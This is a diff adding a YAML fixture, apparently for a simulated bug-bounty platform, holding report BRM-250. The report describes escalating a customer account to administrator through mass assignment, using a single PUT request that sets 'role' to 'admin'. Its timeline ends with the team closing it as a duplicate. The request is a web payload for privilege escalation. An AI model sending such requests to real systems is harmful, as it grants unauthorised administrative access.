@@ -1,0 +1,33 @@
+id: BRM-250
+title: "Role escalation to admin via mass assignment on profile update"
+vulnerability_information: |
+  Hello Bramble security,
+
+  Role escalation to admin via mass assignment on profile update.
+
+  **Request**
+  ```
+  PUT {{base_url}}/api/Users/22
+  {"email":"me@bramble.example","role":"admin"}
+  ```
+
+  **Result**
+  The response and the next login show `role: admin`; the admin pages load.
+
+  **Impact**
+  Any customer can make themselves an administrator.
+
+  I checked hacktivity and didn't see this one disclosed, so hopefully it's new.
+impact: |
+  Any customer can make themselves an administrator.
+timeline:
+  - after: 2d
+    by: team
+    do: comment
+    internal: true
+    message: "Same root cause as {{report:BRM-234}}."
+  - after: 15m
+    by: team
+    do: state
+    state: duplicate
+    message: "Thanks — this was already reported in {{report:BRM-234}}, so we're closing it as a duplicate."
